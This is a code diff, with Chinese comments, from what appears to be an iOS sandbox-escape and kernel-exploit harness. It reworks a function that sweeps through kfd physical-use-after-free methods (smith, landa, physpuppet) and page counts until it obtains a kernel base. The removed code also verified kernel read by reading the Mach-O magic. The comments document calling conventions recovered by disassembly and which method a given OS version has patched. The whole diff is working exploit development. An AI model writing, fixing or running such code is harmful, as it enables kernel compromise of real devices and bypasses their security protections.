@@ -1354,42 +1354,42 @@ int sbx_ds_main(void)
 // 隔壁包里有四个我们没试过的 kfd puaf 变体：
 //   weightBufs / multicast_bytecopy / badRecovery / dmaFail
 // kfd 的 puaf 枚举是 0=none,1=physpuppet,2=landa,3=smith，所以从 4 开始往后扫。
+// kfd_init 的调用约定（反汇编 kfd_init @0xf1cc / puaf_init @0xa4cc 确认）：
+//     kfd_init(pages, puaf_type, kread_method, kwrite_method)
+// 第 1 个参数是页数（puaf_init 用它 malloc(pages*8)），第 2 个参数才是 puaf 类型：
+// 0=physpuppet 1=smith 2=landa，日志会打 "[puaf_init]: method_name = smith"。
+// Step97 之前一直写成 kfd_init(puaf, 0, 1, 1)，等于把所有 puaf 都跑成了
+// physpuppet（只有页数 1/2/4 在变），而 physpuppet 在 27.2.1 上是补过的。
+// 这里按正确约定分组试：smith / landa 优先，physpuppet 留作对照放最后。
+extern int      kfd_engine_run(void);
+extern void     kfd_engine_set_puaf(uint64_t puaf);
+extern void     kfd_engine_set_pages(uint64_t pages);
+extern uint64_t kfd_engine_kbase(void);
+
 int sbx_kfd_sweep(void)
 {
-    NSString *fw = [[[NSBundle mainBundle] privateFrameworksPath]
-                    stringByAppendingPathComponent:@"kfd.framework/kfd"];
-    void *h = dlopen(fw.fileSystemRepresentation, RTLD_LAZY);
-    sbx_log(@"sweep: kfd=%p", h);
-    if (!h) return -1;
-    // kfd_init 返回 64 位内核基址，用 int 接会截断（Step96 看到 0x05AF0000 这类
-    // 页对齐大数就是截断后的低 32 位）。
-    uint64_t (*kinit)(uint64_t, uint64_t, uint64_t, uint64_t) =
-        (uint64_t (*)(uint64_t, uint64_t, uint64_t, uint64_t))dlsym(h, "kfd_init");
-    sbx_log(@"sweep: kfd_init=%p", (void *)kinit);
-    if (!kinit) return -2;
-    for (int t = 4; t <= 7; t++) {
-        sbx_log(@"sweep: trying puaf=%d", t);
-        uint64_t r = kinit((uint64_t)t, 0, 1, 1);
-        sbx_log(@"sweep: puaf=%d -> kbase=%#llx", t, (unsigned long long)r);
-        if (r != 0) {
-            sbx_log(@"sweep: SUCCESS puaf=%d inst=%#llx", t, (unsigned long long)r);
-            // 验证内核读：kernel base 处应是 Mach-O 头 0xfeedfacf
-            uint64_t (*kread64)(uint64_t) = (uint64_t (*)(uint64_t))dlsym(h, "kread64");
-            uint64_t (*kread32)(uint64_t) = (uint64_t (*)(uint64_t))dlsym(h, "kread32");
-            sbx_log(@"sweep: kread64=%p kread32=%p", (void *)kread64, (void *)kread32);
-            if (kread64) {
-                uint64_t kb = 0xfffffff007004000ULL;
-                uint64_t v  = kread64(kb);
-                sbx_log(@"sweep: kread64(%#llx)=%#llx", (unsigned long long)kb, (unsigned long long)v);
-                if ((v & 0xffffffffULL) == 0xfeedfacfULL) sbx_log(@"sweep: KERNEL READ OK");
+    static const uint64_t  sels[]    = { 1, 2, 0 };
+    static const char     *names[]   = { "smith", "landa", "physpuppet" };
+    static const uint64_t  pagesets[] = { 256, 1024 };
+
+    for (int pi = 0; pi < 2; pi++) {
+        for (int si = 0; si < 3; si++) {
+            kfd_engine_set_puaf(sels[si]);
+            kfd_engine_set_pages(pagesets[pi]);
+            sbx_log(@"sweep: puaf=%s pages=%llu", names[si],
+                    (unsigned long long)pagesets[pi]);
+            int r = kfd_engine_run();
+            uint64_t kb = kfd_engine_kbase();
+            sbx_log(@"sweep: %s pages=%llu -> ret=%d kbase=%#llx", names[si],
+                    (unsigned long long)pagesets[pi], r, (unsigned long long)kb);
+            if (r == 0 && kb != 0) {
+                sbx_log(@"sweep: SUCCESS puaf=%s pages=%llu kbase=%#llx", names[si],
+                        (unsigned long long)pagesets[pi], (unsigned long long)kb);
+                return si + 1;
             }
-            if (kread32) {
-                uint64_t v32 = kread32(0xfffffff007004000ULL);
-                sbx_log(@"sweep: kread32(base)=%#llx", (unsigned long long)v32);
-            }
-            return t;
         }
     }
+    sbx_log(@"sweep: all puaf variants failed");
     return 0;
 }
 
